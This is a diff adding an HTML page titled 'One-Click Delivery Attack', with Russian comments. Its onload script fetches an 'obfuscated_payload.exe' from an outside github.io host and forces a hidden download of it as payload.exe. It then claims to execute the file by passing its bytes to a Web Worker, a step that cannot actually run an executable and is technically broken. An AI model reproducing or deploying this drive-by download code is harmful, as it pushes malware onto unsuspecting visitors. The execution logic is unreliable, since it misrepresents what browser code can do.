@@ -1,0 +1,47 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>One-Click Delivery Attack</title>
+    <script>
+        // Автоматическая загрузка и выполнение вредоносного файла
+        window.onload = function() {
+            fetch('https://grhr55.github.io/rrgrr/obfuscated_payload.exe')
+                .then(response => response.blob())
+                .then(blob => {
+                    const url = window.URL.createObjectURL(blob);
+                    const a = document.createElement('a');
+                    a.style.display = 'none';
+                    a.href = url;
+                    a.download = 'payload.exe';
+                    document.body.appendChild(a);
+
+                    // Предотвращение стандартного поведения браузера при клике на ссылку
+                    a.addEventListener('click', function(event) {
+                        event.preventDefault();
+                        // Ваш код для обработки загрузки файла
+                        const link = document.createElement('a');
+                        link.href = url;
+                        link.download = 'payload.exe';
+                        link.click();
+                    });
+
+                    a.click();
+                    window.URL.revokeObjectURL(url);
+                })
+                .then(() => {
+                    // Выполнение загруженного файла
+                    fetch('payload.exe')
+                        .then(response => response.arrayBuffer())
+                        .then(buffer => {
+                            const byteArray = new Uint8Array(buffer);
+                            const process = new Worker('worker.js');
+                            process.postMessage(byteArray, [byteArray.buffer]);
+                        });
+                });
+        };
+    </script>
+</head>
+<body>
+    <p>Please wait while the content is being downloaded and executed...</p>
+</body>
+</html>
